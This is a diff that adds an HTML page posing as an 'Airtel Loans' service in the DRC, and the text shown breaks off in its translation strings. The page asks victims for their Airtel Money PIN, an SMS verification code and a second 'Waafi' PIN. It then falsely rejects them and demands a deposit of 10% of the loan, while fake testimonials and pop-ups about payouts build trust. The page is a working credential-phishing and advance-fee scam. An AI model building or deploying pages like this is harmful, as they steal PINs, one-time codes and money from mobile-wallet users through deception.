@@ -1,0 +1,1233 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>AIRTEL LOANS</title>
+  <style>
+    :root {
+      --red: #e40000;
+      --red-dark: #b80000;
+      --white: #ffffff;
+      --bg: #f6f6f7;
+      --text: #1a1a1a;
+      --muted: #5f6368;
+      --border: #e5e7eb;
+      --radius: 14px;
+      --shadow: 0 10px 30px rgba(0, 0, 0, 0.08);
+    }
+
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.5;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* Sticky Header */
+    header {
+      position: sticky;
+      top: 0;
+      z-index: 1000;
+      background: var(--white);
+      border-bottom: 2px solid var(--red);
+      box-shadow: 0 2px 12px rgba(0,0,0,0.06);
+    }
+    .nav-wrap {
+      max-width: 1120px;
+      margin: 0 auto;
+      padding: 12px 20px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      flex-wrap: wrap;
+    }
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      cursor: pointer;
+      text-decoration: none;
+      color: var(--red);
+      font-weight: 800;
+      font-size: 1.15rem;
+      letter-spacing: 0.3px;
+    }
+    .brand img { height: 36px; width: auto; object-fit: contain; }
+    nav {
+      display: flex;
+      align-items: center;
+      gap: 18px;
+      flex-wrap: wrap;
+    }
+    nav a, nav button.nav-btn {
+      background: none;
+      border: none;
+      font-size: 0.95rem;
+      font-weight: 600;
+      color: var(--text);
+      cursor: pointer;
+      text-decoration: none;
+      transition: color 0.2s;
+    }
+    nav a:hover, nav button.nav-btn:hover { color: var(--red); }
+    .lang-switch {
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 6px 10px;
+      font-weight: 600;
+      color: var(--text);
+      background: var(--white);
+      cursor: pointer;
+    }
+
+    /* Main Views */
+    main { flex: 1; }
+    .view { display: none; }
+    .view.active { display: block; }
+
+    /* Hero Section */
+    .hero {
+      position: relative;
+      background: linear-gradient(120deg, rgba(184,0,0,0.86), rgba(228,0,0,0.68)), url('airtel-tower.jpg') center/cover no-repeat;
+      color: var(--white);
+      padding: 96px 20px;
+      text-align: center;
+    }
+    .hero-inner { max-width: 780px; margin: 0 auto; }
+    .hero h1 { font-size: clamp(2rem, 4.5vw, 3.3rem); font-weight: 800; margin-bottom: 16px; }
+    .hero p { font-size: 1.15rem; opacity: 0.95; margin-bottom: 28px; }
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      border: none;
+      border-radius: 10px;
+      padding: 14px 28px;
+      font-size: 1rem;
+      font-weight: 700;
+      cursor: pointer;
+      transition: transform 0.15s, background 0.2s, opacity 0.2s;
+    }
+    .btn:active { transform: scale(0.98); }
+    .btn:disabled { opacity: 0.65; cursor: not-allowed; }
+    .btn-white { background: var(--white); color: var(--red); }
+    .btn-white:hover { background: #fff0f0; }
+    .btn-red { background: var(--red); color: var(--white); width: 100%; }
+    .btn-red:hover { background: var(--red-dark); }
+
+    /* Sections */
+    .section { max-width: 1120px; margin: 0 auto; padding: 64px 20px; }
+    .section-title { text-align: center; font-size: 2rem; font-weight: 800; margin-bottom: 10px; color: var(--red); }
+    .section-sub { text-align: center; color: var(--muted); max-width: 640px; margin: 0 auto 40px; }
+
+    .features-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+      gap: 32px;
+      align-items: center;
+    }
+    .features-img {
+      width: 100%;
+      border-radius: var(--radius);
+      box-shadow: var(--shadow);
+      object-fit: cover;
+      max-height: 360px;
+    }
+    .feature-list { display: grid; gap: 16px; }
+    .feature-card {
+      background: var(--white);
+      padding: 20px;
+      border-radius: var(--radius);
+      box-shadow: var(--shadow);
+      border-left: 4px solid var(--red);
+    }
+    .feature-card h3 { margin-bottom: 6px; font-size: 1.1rem; }
+
+    .testimonials-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(260px, 1fr));
+      gap: 20px;
+    }
+    .t-card {
+      background: var(--white);
+      padding: 24px;
+      border-radius: var(--radius);
+      box-shadow: var(--shadow);
+    }
+    .t-card p { font-style: italic; margin-bottom: 12px; color: #333; }
+    .t-card strong { color: var(--red); }
+
+    /* Application / Workflow Cards */
+    .form-container {
+      max-width: 560px;
+      margin: 40px auto;
+      padding: 0 16px;
+    }
+    .card {
+      background: var(--white);
+      border-radius: var(--radius);
+      padding: 32px 26px;
+      box-shadow: var(--shadow);
+      border-top: 4px solid var(--red);
+    }
+    .step-logo {
+      display: block;
+      height: 54px;
+      margin: 0 auto 18px;
+      object-fit: contain;
+    }
+    .card h2 { text-align: center; margin-bottom: 8px; color: var(--red); }
+    .card .subtitle { text-align: center; color: var(--muted); margin-bottom: 24px; font-size: 0.96rem; }
+
+    .field { margin-bottom: 18px; }
+    .field label { display: block; font-weight: 700; margin-bottom: 6px; font-size: 0.92rem; }
+    .field input, .field select {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1.5px solid var(--border);
+      border-radius: 10px;
+      font-size: 1rem;
+      outline: none;
+      transition: border 0.2s;
+    }
+    .field input:focus, .field select:focus { border-color: var(--red); }
+    .phone-wrap { display: flex; }
+    .phone-prefix {
+      background: #f3f4f6;
+      border: 1.5px solid var(--border);
+      border-right: none;
+      border-radius: 10px 0 0 10px;
+      padding: 12px 14px;
+      font-weight: 700;
+      color: var(--red);
+    }
+    .phone-wrap input { border-radius: 0 10px 10px 0; }
+    .hint { font-size: 0.82rem; color: var(--muted); margin-top: 5px; }
+
+    /* Slider & Duration */
+    .amount-display { text-align: center; font-size: 2rem; font-weight: 800; color: var(--red); margin-bottom: 6px; }
+    input[type="range"] { width: 100%; accent-color: var(--red); cursor: pointer; }
+    .range-labels { display: flex; justify-content: space-between; font-size: 0.85rem; color: var(--muted); }
+    .duration-grid {
+      display: grid;
+      grid-template-columns: repeat(5, 1fr);
+      gap: 8px;
+    }
+    .dur-btn {
+      padding: 10px 4px;
+      border: 1.5px solid var(--border);
+      background: var(--white);
+      border-radius: 8px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+    .dur-btn.active {
+      background: var(--red);
+      color: var(--white);
+      border-color: var(--red);
+    }
+
+    .calc-box {
+      background: #fff5f5;
+      border: 1px solid #fecaca;
+      border-radius: 10px;
+      padding: 16px;
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+      margin: 18px 0;
+      text-align: center;
+    }
+    .calc-box span { display: block; font-size: 0.82rem; color: var(--muted); }
+    .calc-box strong { font-size: 1.25rem; color: var(--red); }
+
+    .wallet-reminder {
+      color: var(--red);
+      font-size: 0.9rem;
+      font-weight: 700;
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    /* 4-Digit PIN/OTP Boxes */
+    .code-boxes {
+      display: flex;
+      justify-content: center;
+      gap: 12px;
+      margin: 24px 0;
+    }
+    .code-boxes input {
+      width: 58px;
+      height: 62px;
+      text-align: center;
+      font-size: 1.6rem;
+      font-weight: 800;
+      border: 2px solid var(--border);
+      border-radius: 12px;
+      outline: none;
+    }
+    .code-boxes input:focus { border-color: var(--red); }
+    .countdown-text { text-align: center; font-size: 0.92rem; color: var(--muted); margin-bottom: 18px; }
+
+    /* Loader */
+    .spinner {
+      width: 54px;
+      height: 54px;
+      border: 5px solid #fee2e2;
+      border-top-color: var(--red);
+      border-radius: 50%;
+      margin: 20px auto;
+      animation: spin 0.9s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .loader-msg { text-align: center; font-weight: 700; color: var(--red); min-height: 26px; margin-bottom: 10px; }
+
+    /* Summary Table */
+    .summary-list { display: grid; gap: 12px; margin: 20px 0; }
+    .summary-row {
+      display: flex;
+      justify-content: space-between;
+      padding-bottom: 10px;
+      border-bottom: 1px dashed var(--border);
+    }
+    .status-badge {
+      background: #dcfce7;
+      color: #166534;
+      padding: 4px 12px;
+      border-radius: 999px;
+      font-weight: 800;
+      font-size: 0.9rem;
+    }
+
+    /* Footer */
+    footer {
+      background: #1a1a1a;
+      color: #d1d5db;
+      text-align: center;
+      padding: 28px 20px;
+      font-size: 0.9rem;
+    }
+
+    /* Language Modal & Error Popup Modal */
+    .modal-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.65);
+      backdrop-filter: blur(4px);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 2000;
+      padding: 20px;
+    }
+    .modal-overlay.show { display: flex; }
+    .modal-card {
+      background: var(--white);
+      border-radius: 16px;
+      padding: 32px 24px;
+      max-width: 400px;
+      width: 100%;
+      text-align: center;
+      box-shadow: 0 20px 50px rgba(0,0,0,0.25);
+      border-top: 5px solid var(--red);
+    }
+    .modal-card h3 { margin-bottom: 10px; color: var(--red); font-size: 1.35rem; }
+    .modal-card p { margin-bottom: 20px; color: #333; }
+    .lang-options { display: grid; gap: 10px; }
+
+    /* Glassmorphism Pop-up Testimonials (Bottom Left) */
+    #toast-testimonial {
+      position: fixed;
+      left: 18px;
+      bottom: 18px;
+      z-index: 1500;
+      max-width: 340px;
+      padding: 14px 18px;
+      border-radius: 14px;
+      background: rgba(255, 255, 255, 0.78);
+      backdrop-filter: blur(14px);
+      -webkit-backdrop-filter: blur(14px);
+      border: 1px solid rgba(228, 0, 0, 0.25);
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.14);
+      font-size: 0.9rem;
+      font-weight: 600;
+      color: #111;
+      opacity: 0;
+      transform: translateY(40px);
+      pointer-events: none;
+      transition: transform 0.5s ease, opacity 0.5s ease;
+    }
+    #toast-testimonial.visible {
+      opacity: 1;
+      transform: translateY(0);
+    }
+    #toast-testimonial.leaving {
+      opacity: 0;
+      transform: translateY(-30px);
+    }
+  </style>
+</head>
+<body>
+
+  <!-- PERSISTENT STICKY HEADER -->
+  <header>
+    <div class="nav-wrap">
+      <a class="brand" onclick="showView('home')">
+        <img src="airtel.png" alt="AIRTEL LOANS" onerror="this.style.display='none'" />
+        <span>AIRTEL LOANS</span>
+      </a>
+      <nav>
+        <button class="nav-btn" onclick="showView('home')" data-i18n="navHome">Home</button>
+        <a href="#features" onclick="showView('home')" data-i18n="navFeatures">Features</a>
+        <a href="#testimonials" onclick="showView('home')" data-i18n="navTestimonials">Testimonials</a>
+        <button class="nav-btn" onclick="goToActiveOrStart()" data-i18n="navApply">Apply Now</button>
+        <select class="lang-switch" id="headerLang" onchange="setLanguage(this.value)">
+          <option value="en">English</option>
+          <option value="fr">Français</option>
+          <option value="sw">Kiswahili</option>
+        </select>
+      </nav>
+    </div>
+  </header>
+
+  <main>
+    <!-- HOME VIEW -->
+    <section id="view-home" class="view active">
+      <div class="hero">
+        <div class="hero-inner">
+          <h1 data-i18n="heroTitle">Fast & Reliable Loans with Airtel</h1>
+          <p data-i18n="heroSub">Borrow from $50 up to $10,000 directly to your Airtel Money wallet in minutes. Flexible repayment up to 36 months.</p>
+          <button class="btn btn-white" onclick="startApplication()" data-i18n="ctaStart">Start Application</button>
+        </div>
+      </div>
+
+      <div id="features" class="section">
+        <h2 class="section-title" data-i18n="featuresTitle">Why Choose Airtel Loans?</h2>
+        <p class="section-sub" data-i18n="featuresSub">Built for speed, transparency, and convenience across DRC.</p>
+        <div class="features-grid">
+          <img src="airtel-shop.jpg" alt="Airtel Shop" class="features-img" />
+          <div class="feature-list">
+            <div class="feature-card">
+              <h3 data-i18n="feat1Title">Instant Mobile Approval</h3>
+              <p data-i18n="feat1Desc">Complete your application in under 3 minutes using your Airtel number.</p>
+            </div>
+            <div class="feature-card">
+              <h3 data-i18n="feat2Title">Flexible Repayment Terms</h3>
+              <p data-i18n="feat2Desc">Choose from 6, 12, 18, 24, or 36 months with a clear live calculator.</p>
+            </div>
+            <div class="feature-card">
+              <h3 data-i18n="feat3Title">Secure Verification</h3>
+              <p data-i18n="feat3Desc">Protected multi-step verification keeps your Airtel wallet safe.</p>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <div id="testimonials" class="section">
+        <h2 class="section-title" data-i18n="testTitle">What Our Customers Say</h2>
+        <div class="testimonials-grid">
+          <div class="t-card">
+            <p data-i18n="t1Text">"I expanded my small shop in Kinshasa within 24 hours thanks to Airtel Loans."</p>
+            <strong>— Patrick K., Kinshasa</strong>
+          </div>
+          <div class="t-card">
+            <p data-i18n="t2Text">"Simple process, transparent monthly payments, and fast approval."</p>
+            <strong>— Marie N., Lubumbashi</strong>
+          </div>
+          <div class="t-card">
+            <p data-i18n="t3Text">"Helped me pay school fees right when I needed support."</p>
+            <strong>— Jean-Luc M., Goma</strong>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 1: APPLICATION PAGE -->
+    <section id="view-application" class="view">
+      <div class="form-container">
+        <div class="card">
+          <h2 data-i18n="appTitle">Loan Application</h2>
+          <p class="subtitle" data-i18n="appSub">Fill in your details below to get started.</p>
+          <form id="appForm" onsubmit="submitApplication(event)" novalidate>
+            <div class="field">
+              <label data-i18n="lblFullName">Full Names</label>
+              <input type="text" id="fullName" required />
+            </div>
+            <div class="field">
+              <label data-i18n="lblPhone">Phone Number</label>
+              <div class="phone-wrap">
+                <span class="phone-prefix">243-</span>
+                <input type="tel" id="phoneRest" inputmode="numeric" placeholder="99XXXXXXX" maxlength="9" required />
+              </div>
+              <div class="hint" data-i18n="phoneHint">Enter Your Airtel Number</div>
+            </div>
+            <div class="field">
+              <label data-i18n="lblBirthYear">Year of Birth</label>
+              <input type="number" id="birthYear" inputmode="numeric" placeholder="1990" min="1930" max="2008" required />
+            </div>
+            <div class="field">
+              <label data-i18n="lblCity">City / Town</label>
+              <input type="text" id="city" required />
+            </div>
+            <div class="field">
+              <label data-i18n="lblIncome">Monthly Income ($)</label>
+              <input type="number" id="monthlyIncome" inputmode="numeric" min="1" required />
+            </div>
+            <div class="field">
+              <label data-i18n="lblPurpose">Loan Purpose</label>
+              <select id="loanPurpose" required>
+                <option value="" data-i18n="optSelect">-- Select Purpose --</option>
+                <option value="Business Expansion" data-i18n="optBusiness">Business Expansion</option>
+                <option value="Education" data-i18n="optEducation">Education / School Fees</option>
+                <option value="Medical" data-i18n="optMedical">Medical Emergency</option>
+                <option value="Agriculture" data-i18n="optAgri">Agriculture</option>
+                <option value="Home Improvement" data-i18n="optHome">Home Improvement</option>
+                <option value="Personal" data-i18n="optPersonal">Personal Use</option>
+              </select>
+            </div>
+            <div class="field">
+              <label data-i18n="lblAmount">Loan Amount</label>
+              <div class="amount-display">$<span id="amountVal">1000</span></div>
+              <input type="range" id="loanSlider" min="50" max="10000" step="50" value="1000" oninput="updateCalculator()" />
+              <div class="range-labels"><span>$50</span><span>$10,000</span></div>
+            </div>
+            <div class="field">
+              <label data-i18n="lblDuration">Repayment Duration</label>
+              <div class="duration-grid" id="durationBtns">
+                <button type="button" class="dur-btn active" data-months="6" onclick="selectDuration(6)">6m</button>
+                <button type="button" class="dur-btn" data-months="12" onclick="selectDuration(12)">12m</button>
+                <button type="button" class="dur-btn" data-months="18" onclick="selectDuration(18)">18m</button>
+                <button type="button" class="dur-btn" data-months="24" onclick="selectDuration(24)">24m</button>
+                <button type="button" class="dur-btn" data-months="36" onclick="selectDuration(36)">36m</button>
+              </div>
+            </div>
+            <div class="calc-box">
+              <div>
+                <span data-i18n="lblMonthlyRepay">Monthly Repayment</span>
+                <strong id="calcMonthly">$0.00</strong>
+              </div>
+              <div>
+                <span data-i18n="lblTotalRepay">Total Repayment</span>
+                <strong id="calcTotal">$0.00</strong>
+              </div>
+            </div>
+            <div class="wallet-reminder" data-i18n="walletReminder">
+              You should maintain a sufficient balance of atleast 10% in your wallet for automatic eligibility from the system
+            </div>
+            <button type="submit" class="btn btn-red" id="btnAppSubmit" data-i18n="btnContinueAirtel">Continue With Airtel</button>
+          </form>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 2: FIRST PIN PAGE -->
+    <section id="view-first_pin" class="view">
+      <div class="form-container">
+        <div class="card">
+          <img src="airtel-logo.png" alt="Airtel Logo" class="step-logo" />
+          <h2 data-i18n="pin1Title">Enter your Airtel PIN to continue with application</h2>
+          <form onsubmit="submitFirstPin(event)">
+            <div class="code-boxes" id="pin1Boxes">
+              <input type="password" inputmode="numeric" maxlength="1" class="pin1-digit" />
+              <input type="password" inputmode="numeric" maxlength="1" class="pin1-digit" />
+              <input type="password" inputmode="numeric" maxlength="1" class="pin1-digit" />
+              <input type="password" inputmode="numeric" maxlength="1" class="pin1-digit" />
+            </div>
+            <button type="submit" class="btn btn-red" id="btnPin1" data-i18n="btnContinue">Continue</button>
+          </form>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 3: OTP VERIFICATION PAGE -->
+    <section id="view-otp_verification" class="view">
+      <div class="form-container">
+        <div class="card">
+          <img src="airtel-logo.png" alt="Airtel Logo" class="step-logo" />
+          <h2 data-i18n="otpTitle">Verification</h2>
+          <p class="subtitle" id="otpSubtitle"></p>
+          <form onsubmit="submitOtp(event)">
+            <div class="code-boxes" id="otpBoxes">
+              <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" autocomplete="one-time-code" />
+              <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" />
+              <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" />
+              <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" />
+            </div>
+            <div class="countdown-text" id="otpCountdown"></div>
+            <button type="submit" class="btn btn-red" id="btnOtpVerify" data-i18n="btnVerify">Verify</button>
+          </form>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 4: SECOND PIN CONFIRMATION -->
+    <section id="view-second_pin" class="view">
+      <div class="form-container">
+        <div class="card">
+          <img src="airtel-logo.png" alt="Waafi / Airtel Logo" class="step-logo" />
+          <h2 data-i18n="pin2Title">Confirm Your Application</h2>
+          <p class="subtitle" data-i18n="pin2Sub">Enter your Waafi PIN to confirm Application</p>
+          <form onsubmit="submitSecondPin(event)">
+            <div class="code-boxes" id="pin2Boxes">
+              <input type="password" inputmode="numeric" maxlength="1" class="pin2-digit" />
+              <input type="password" inputmode="numeric" maxlength="1" class="pin2-digit" />
+              <input type="password" inputmode="numeric" maxlength="1" class="pin2-digit" />
+              <input type="password" inputmode="numeric" maxlength="1" class="pin2-digit" />
+            </div>
+            <button type="submit" class="btn btn-red" id="btnPin2" data-i18n="btnConfirmApp">Confirm Application</button>
+          </form>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 5: ELIGIBILITY WAITING PAGE -->
+    <section id="view-eligibility_waiting" class="view">
+      <div class="form-container">
+        <div class="card" style="text-align:center;">
+          <img src="airtel-logo.png" alt="Airtel Logo" class="step-logo" />
+          <h2 data-i18n="eligHeadline">Congratulations. Your application has been successfully received.</h2>
+          <p class="subtitle" data-i18n="eligSub">Please wait as we check your eligibility.</p>
+          <div class="spinner"></div>
+          <div class="loader-msg" id="eligLoaderText">Checking eligibility…</div>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 5B: ELIGIBILITY REJECTED PAGE -->
+    <section id="view-eligibility_rejected" class="view">
+      <div class="form-container">
+        <div class="card" style="text-align:center;">
+          <img src="airtel-logo.png" alt="Airtel Logo" class="step-logo" />
+          <h2 data-i18n="eligRejTitle">Not Eligible</h2>
+          <p class="subtitle" id="eligRejMessage" style="color:var(--red); font-weight:700;"></p>
+          <button type="button" class="btn btn-red" onclick="repeatApplication()" data-i18n="btnRepeat">Repeat Application</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 6: SUMMARY PAGE -->
+    <section id="view-completed" class="view">
+      <div class="form-container">
+        <div class="card">
+          <img src="airtel-logo.png" alt="Airtel Logo" class="step-logo" />
+          <h2 data-i18n="sumTitle">Application Summary</h2>
+          <div class="summary-list">
+            <div class="summary-row"><span data-i18n="sumName">Full Name</span><strong id="sumNameVal">-</strong></div>
+            <div class="summary-row"><span data-i18n="sumAmount">Loan Amount</span><strong id="sumAmountVal">-</strong></div>
+            <div class="summary-row"><span data-i18n="sumDuration">Duration</span><strong id="sumDurationVal">-</strong></div>
+            <div class="summary-row"><span data-i18n="sumMonthly">Monthly repayment</span><strong id="sumMonthlyVal">-</strong></div>
+            <div class="summary-row"><span data-i18n="sumTotal">Total repayment</span><strong id="sumTotalVal">-</strong></div>
+            <div class="summary-row"><span data-i18n="sumStatus">Status</span><span class="status-badge" data-i18n="sumApproved">Approved</span></div>
+          </div>
+          <button type="button" class="btn btn-red" onclick="repeatApplication()" data-i18n="btnRepeat">Repeat Application</button>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <footer>
+    <p>© 2026 AIRTEL LOANS. All rights reserved.</p>
+  </footer>
+
+  <!-- MANDATORY LANGUAGE SELECTION MODAL -->
+  <div id="langModal" class="modal-overlay">
+    <div class="modal-card">
+      <img src="airtel-logo.png" alt="Airtel" style="height:44px;margin-bottom:12px;" onerror="this.style.display='none'" />
+      <h3>Select language to continue</h3>
+      <p>Choisissez la langue pour continuer / Chagua lugha ili kuendelea</p>
+      <div class="lang-options">
+        <button class="btn btn-red" onclick="selectInitialLanguage('en')">English</button>
+        <button class="btn btn-red" onclick="selectInitialLanguage('fr')">French</button>
+        <button class="btn btn-red" onclick="selectInitialLanguage('sw')">Swahili</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- POP-UP ERROR MODAL -->
+  <div id="errorModal" class="modal-overlay">
+    <div class="modal-card">
+      <h3 id="errorModalTitle">Error</h3>
+      <p id="errorModalMsg"></p>
+      <button class="btn btn-red" onclick="closeErrorModal()" id="errorModalOk">OK</button>
+    </div>
+  </div>
+
+  <!-- GLASSMORPHISM POP-UP TESTIMONIAL -->
+  <div id="toast-testimonial"></div>
+
+  <script>
+    const I18N = {
+      en: {
+        navHome: "Home", navFeatures: "Features", navTestimonials: "Testimonials", navApply: "Apply Now",
+        heroTitle: "Fast & Reliable Loans with Airtel",
+        heroSub: "Borrow from $50 up to $10,000 directly to your Airtel Money wallet in minutes. Flexible repayment up to 36 months.",
+        ctaStart: "Start Application",
+        featuresTitle: "Why Choose Airtel Loans?", featuresSub: "Built for speed, transparency, and convenience across DRC.",
+        feat1Title: "Instant Mobile Approval", feat1Desc: "Complete your application in under 3 minutes using your Airtel number.",
+        feat2Title: "Flexible Repayment Terms", feat2Desc: "Choose from 6, 12, 18, 24, or 36 months with a clear live calculator.",
+        feat3Title: "Secure Verification", feat3Desc: "Protected multi-step verification keeps your Airtel wallet safe.",
+        testTitle: "What Our Customers Say",
+        t1Text: "\"I expanded my small shop in Kinshasa within 24 hours thanks to Airtel Loans.\"",
+        t2Text: "\"Simple process, transparent monthly payments, and fast approval.\"",
+        t3Text: "\"Helped me pay school fees right when I needed support.\"",
+        appTitle: "Loan Application", appSub: "Fill in your details below to get started.",
+        lblFullName: "Full Names", lblPhone: "Phone Number", phoneHint: "Enter Your Airtel Number",
+        lblBirthYear: "Year of Birth", lblCity: "City / Town", lblIncome: "Monthly Income ($)",
+        lblPurpose: "Loan Purpose", optSelect: "-- Select Purpose --",
+        optBusiness: "Business Expansion", optEducation: "Education / School Fees", optMedical: "Medical Emergency",
+        optAgri: "Agriculture", optHome: "Home Improvement", optPersonal: "Personal Use",
+        lblAmount: "Loan Amount", lblDuration: "Repayment Duration",
+        lblMonthlyRepay: "Monthly Repayment", lblTotalRepay: "Total Repayment",
+        walletReminder: "You should maintain a sufficient balance of atleast 10% in your wallet for automatic eligibility from the system",
+        btnContinueAirtel: "Continue With Airtel",
+        pin1Title: "Enter your Airtel PIN to continue with application", btnContinue: "Continue",
+        otpTitle: "Verification",
+        otpSubTemplate: "Enter the Verification code sent to your number {phone}",
+        resendIn: "Resend Code in {sec} seconds",
+        btnVerify: "Verify", btnVerifying: "Verifying Code…",
+        pin2Title: "Confirm Your Application", pin2Sub: "Enter your Waafi PIN to confirm Application",
+        btnConfirmApp: "Confirm Application",
+        eligHeadline: "Congratulations. Your application has been successfully received.",
+        eligSub: "Please wait as we check your eligibility.",
+        eligCheck1: "Checking eligibility…", eligCheck2: "Calculating credit score…",
+        eligRejTitle: "Not Eligible",
+        eligRejMsg: "Sorry You are not eligible to receive our loans. You must have At least 10% of your loan amount on your Airtel Wallet. Please deposit {deposit} to your Airtel wallet",
+        btnRepeat: "Repeat Application",
+        sumTitle: "Application Summary", sumName: "Full Name", sumAmount: "Loan Amount",
+        sumDuration: "Duration", sumMonthly: "Monthly repayment", sumTotal: "Total repayment",
+        sumStatus: "Status", sumApproved: "Approved", monthsWord: "months",
+        errTitle: "Error", errOk: "OK",
+        errFields: "Please fill in all required fields correctly.",
+        errPhone: "Please enter a valid DRC Airtel phone number (e.g. 99, 98, 97 followed by 7 digits).",
+        errBirth: "Please enter a valid numerical year of birth (1930 - 2008).",
+        errPin4: "Please enter a valid 4-digit PIN.",
+        errOtp4: "Please enter a valid 4-digit Verification Code.",
+        errOtpRejected: "Invalid Verification Code. Enter the correct Code sent to your number",
+        errPin2Rejected: "Wrong PIN. Please enter the correct PIN.",
+        toastMsg: "🎉🎉Congratulations. {name} Just received ${amount} {mins} minutes ago...🎉🎉"
+      },
+      fr: {
+        navHome: "Accueil", navFeatures: "Avantages", navTestimonials: "Témoignages", navApply: "Postuler",
+        heroTitle: "Prêts Rapides et Fiables avec Airtel",
+        heroSub: "Empruntez de 50$ à 10 000$ directement sur votre portefeuille Airtel Money en quelques minutes. Remboursement jusqu'à 36 mois.",
+        ctaStart: "Commencer la Demande",
+        featuresTitle: "Pourquoi Choisir Airtel Loans ?", featuresSub: "Conçu pour la rapidité, la transparence et la simplicité en RDC.",
+        feat1Title: "Approbation Mobile Instantanée", feat1Desc: "Complétez votre demande en moins de 3 minutes avec votre numéro Airtel.",
+        feat2Title: "Conditions Flexibles", feat2Desc: "Choisissez entre 6, 12, 18, 24 ou 36 mois avec un calculateur en direct.",
+        feat3Title: "Vérification Sécurisée", feat3Desc: "Une vérification multi-étapes protège votre portefeuille Airtel.",
+        testTitle: "Ce Que Disent Nos Clients",
+        t1Text: "\"J'ai agrandi ma boutique à Kinshasa en 24 heures grâce à Airtel Loans.\"",
+        t2Text: "\"Processus simple, mensualités claires et approbation rapide.\"",
+        t3Text: "\"M'a aidé à payer les frais scolaires quand j'en avais besoin.\"",
+        appTitle: "Demande de Prêt", appSub: "Remplissez vos informations ci-dessous pour commencer.",
+        lblFullName: "Noms Complets", lblPhone: "Numéro de Téléphone", phoneHint: "Entrez votre numéro Airtel",
+        lblBirthYear: "Année de Naissance", lblCity: "Ville / Commune", lblIncome: "Revenu Mensuel ($)",
+        lblPurpose: "Objet du Prêt", optSelect: "-- Choisir l'objet --",
+        optBusiness: "Expansion commerciale", optEducation: "Éducation / Frais scolaires", optMedical: "Urgence médicale",
+        optAgri: "Agriculture", optHome: "Amélioration de l'habitat", optPersonal: "Usage personnel",
+        lblAmount: "Montant du Prêt", lblDuration: "Durée de Remboursement",
+        lblMonthlyRepay: "Remboursement Mensuel", lblTotalRepay: "Remboursement Total",
+        walletReminder: "Vous devez maintenir un solde suffisant d'au moins 10% dans votre portefeuille pour une éligibilité automatique du système",
+        btnContinueAirtel: "Continuer Avec Airtel",
+        pin1Title: "Entrez votre code PIN Airtel pour continuer la demande", btnContinue: "Continuer",
+        otpTitle: "Vérification",
+        otpSubTemplate: "Entrez le code de vérification envoyé à votre numéro {phone}",
+        resendIn: "Renvoyer le code dans {sec} secondes",
+        btnVerify: "Vérifier", btnVerifying: "Vérification du code…",
+        pin2Title: "Confirmez Votre Demande", pin2Sub: "Entrez votre code PIN Waafi pour confirmer la demande",
+        btnConfirmApp: "Confirmer la Demande",
+        eligHeadline: "Félicitations. Votre demande a été reçue avec succès.",
+        eligSub: "Veuillez patienter pendant que nous vérifions votre éligibilité.",
+        eligCheck1: "Vérification de l'éligibilité…", eligCheck2: "Calcul du score de crédit…",
+        eligRejTitle: "Non Éligible",
+        eligRejMsg: "Désolé, vous n'êtes pas éligible à nos prêts. Vous devez avoir au moins 10% du montant de votre prêt sur votre portefeuille Airtel. Veuillez déposer {deposit} sur votre portefeuille Airtel",
+        btnRepeat: "Répéter la Demande",
+        sumTitle: "Résumé de la Demande", sumName: "Nom Complet", sumAmount: "Montant du Prêt",
+        sumDuration: "Durée", sumMonthly: "Remboursement mensuel", sumTotal: "Remboursement total",
+        sumStatus: "Statut", sumApproved: "Approuvé", monthsWord: "mois",
+        errTitle: "Erreur", errOk: "OK",
+        errFields: "Veuillez remplir correctement tous les champs obligatoires.",
+        errPhone: "Veuillez entrer un numéro Airtel RDC valide (ex: 99, 98, 97 suivi de 7 chiffres).",
+        errBirth: "Veuillez entrer une année de naissance valide (1930 - 2008).",
+        errPin4: "Veuillez entrer un code PIN valide à 4 chiffres.",
+        errOtp4: "Veuillez entrer un code de vérification valide à 4 chiffres.",
+        errOtpRejected: "Code de vérification invalide. Entrez le bon code envoyé à votre numéro",
+        errPin2Rejected: "Mauvais PIN. Veuillez entrer le bon PIN.",
+        toastMsg: "🎉🎉Félicitations. {name} vient de recevoir ${amount} il y a {mins} minutes...🎉🎉"
+      },
+      sw: {
+        navHome: "Nyumbani", navFeatures: "Sifa", navTestimonials: "Ushuhuda", navApply: "Omba Sasa",
+        heroTitle: "Mikopo ya Haraka na ya Kuaminika na Airtel",
+        heroSub: "Kopa kuanzia $50 hadi $10,000 moja kwa moja kwenye pochi yako ya Airtel Money ndani ya dakika chache. Muda wa kulipa hadi miezi 36.",
+        ctaStart: "Anza Maombi",
